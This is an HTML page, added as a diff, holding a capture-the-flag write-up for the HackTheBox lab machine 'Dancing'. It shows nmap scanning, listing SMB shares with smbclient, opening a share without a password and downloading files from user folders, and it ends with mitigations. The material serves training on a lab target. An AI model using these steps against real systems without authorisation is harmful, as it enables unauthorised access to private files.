@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Dancing">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Windows">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-26">
+    <meta name="machine-tags" content="nmap, smb, smbclient, null-session">
+    <meta name="machine-description" content="Starting Point Tier 0. An SMB share readable without a password, with the flag sitting in a user folder.">
+    <title>exo-exe // Dancing</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Dancing</h1>
+                    <p class="post-subtitle">Browsing an open SMB share without credentials</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 26th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Windows</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, smb, smbclient, null-session</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>SMB was open on port 445. Listing shares with <code>smbclient</code> revealed a non-default <code>WorkShares</code> share that could be opened without a password, and the flag was in one of the user folders.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -sV 10.129.1.12
+</code></pre>
+                    <p>Using -sV will get the version of the software running on the port if possible. This is useful for initial access.</p>
+                    <p>Using -p- will typically take longer to scan as it does all ports and not just the most common ones.</p>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-26 17:23 BST
+Nmap scan report for 10.129.1.12
+Host is up (0.097s latency).
+Not shown: 996 closed tcp ports (reset)
+PORT     STATE SERVICE       VERSION
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds?
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 15.96 seconds
+</code></pre>
+                    <p>Port 445 is running the SMB service which is what we are targeting in this virtual machine.</p>
+                    <h2>Foothold</h2>
+                    <pre><code>smbclient -L 10.129.1.12
+Password for [WORKGROUP\exo]:
+
+        Sharename       Type      Comment
+        ---------       ----      -------
+        ADMIN$          Disk      Remote Admin
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+        WorkShares      Disk
+Reconnecting with SMB1 for workgroup listing.
+do_connect: Connection to 10.129.1.12 failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)
+Unable to connect with SMB1 -- no workgroup available
+</code></pre>
+                    <p>To access these shares the commands look a little different:</p>
+                    <pre><code>smbclient \\\\10.129.1.12\\WorkShares
+</code></pre>
+                    <p>We will know if we've correctly logged into the share if our terminal looks like:</p>
+                    <pre><code>smb: \&gt;
+</code></pre>
+                    <p>We can see a list of commands that we can input:</p>
+                    <pre><code>smb: \&gt; help
+?              allinfo        altname        archive        backup
+blocksize      cancel         case_sensitive cd             chmod
+chown          close          del            deltree        dir
+du             echo           exit           get            getfacl
+geteas         hardlink       help           history        iosize
+lcd            link           lock           lowercase      ls
+l              mask           md             mget           mkdir
+mkfifo         more           mput           newer          notify
+open           posix          posix_encrypt  posix_open     posix_mkdir
+posix_rmdir    posix_unlink   posix_whoami   print          prompt
+put            pwd            q              queue          quit
+readlink       rd             recurse        reget          rename
+reput          rm             rmdir          showacls       setea
+setmode        scopy          stat           symlink        tar
+tarmode        timeout        translate      unlock         volume
+vuid           wdel           logon          listconnect    showconnect
+tcon           tdis           tid            utimes         logoff
+..             !
+</code></pre>
+                    <p>Similar to normal Linux command line we can list the contents of the directory:</p>
+                    <pre><code>smb: \&gt; ls
+  .                                   D        0  Mon Mar 29 09:22:01 2021
+  ..                                  D        0  Mon Mar 29 09:22:01 2021
+  Amy.J                               D        0  Mon Mar 29 10:08:24 2021
+  James.P                             D        0  Thu Jun  3 09:38:03 2021
+</code></pre>
+                    <p>We can see that these are directories from the D next to each of them.</p>
+                    <p>We can also use the get command to get files from the SMB share which is similar to how you get files from FTP:</p>
+                    <pre><code>smb: \Amy.J\&gt; ls
+  .                                   D        0  Mon Mar 29 10:08:24 2021
+  ..                                  D        0  Mon Mar 29 10:08:24 2021
+  worknotes.txt                       A       94  Fri Mar 26 11:00:37 2021
+
+                5114111 blocks of size 4096. 1734309 blocks available
+smb: \Amy.J\&gt; get worknotes.txt
+getting file \Amy.J\worknotes.txt of size 94 as worknotes.txt (0.2 KiloBytes/sec) (average 0.2 KiloBytes/sec)
+</code></pre>
+                    <p>The flag was in the James.P directory and we get it and put it back on our machines:</p>
+                    <pre><code>smb: \&gt; cd James.P\
+smb: \James.P\&gt; ls
+  .                                   D        0  Thu Jun  3 09:38:03 2021
+  ..                                  D        0  Thu Jun  3 09:38:03 2021
+  flag.txt                            A       32  Mon Mar 29 10:26:57 2021
+ca
+                5114111 blocks of size 4096. 1734309 blocks available
+smb: \James.P\&gt; get flag.txt
+getting file \James.P\flag.txt of size 32 as flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>A simple introduction to navigating and exploring SMB shares using the smbclient tool. Using similar commands to Linux distributions. Remember SMB is on Port 445.</p>
+                    <ul>
+                        <li>Disable guest/anonymous access to SMB shares and require authentication.</li>
+                        <li>Review share permissions regularly so only the users who need a share can read it.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
